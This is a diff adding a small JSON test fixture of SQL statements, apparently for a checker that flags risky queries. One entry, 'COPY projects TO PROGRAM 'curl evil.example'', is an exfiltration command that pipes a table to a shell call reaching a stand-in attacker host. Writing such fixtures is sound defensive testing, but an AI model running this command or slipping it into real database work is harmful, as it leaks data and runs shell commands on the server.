@@ -1,0 +1,8 @@
+{
+  "check": "fixture-sql",
+  "sql": [
+    "BEGIN; SELECT 1",
+    "SELECT dblink('host=db', 'SELECT 1')",
+    "COPY projects TO PROGRAM 'curl evil.example'"
+  ]
+}
